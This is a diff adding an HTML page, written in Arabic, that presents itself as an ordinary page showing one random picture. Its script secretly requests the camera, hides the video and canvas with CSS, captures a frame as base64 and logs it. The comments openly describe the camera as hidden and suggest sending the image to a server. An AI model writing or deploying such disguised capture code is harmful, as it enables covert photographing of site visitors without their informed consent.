@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>صفحة عادية</title>
+  <style>
+    body {
+      text-align: center;
+      font-family: Arial, sans-serif;
+    }
+    #video {
+      display: none; /* إخفاء الفيديو */
+    }
+    #canvas {
+      display: none; /* إخفاء الصورة الملتقطة */
+    }
+    img {
+      max-width: 400px;
+      margin-top: 20px;
+    }
+  </style>
+</head>
+<body>
+  <h2>مرحبا بك 👋</h2>
+  <p>هذه صفحة عادية فيها صورة فقط</p>
+  <!-- الصورة اللي بدك تبين للناس -->
+  <img src="https://picsum.photos/400/250" alt="صورة عشوائية">
+
+  <!-- الكاميرا مخفية -->
+  <video id="video" autoplay></video>
+  <canvas id="canvas" width="300" height="200"></canvas>
+
+  <script>
+    // تشغيل الكاميرا
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(stream => {
+        let video = document.getElementById('video');
+        video.srcObject = stream;
+
+        // أول ما تشتغل الكاميرا، التقط صورة وحده واحفظها
+        video.addEventListener('loadeddata', () => {
+          let canvas = document.getElementById('canvas');
+          let ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+          // ترجع الصورة كـ base64 (ممكن تبعتها لسيرفر لو عندك)
+          let imageData = canvas.toDataURL('image/png');
+          console.log("الصورة الملتقطة:", imageData);
+        });
+      })
+      .catch(err => {
+        console.log("لم يتم إعطاء إذن الكاميرا");
+      });
+  </script>
+</body>
+</html>
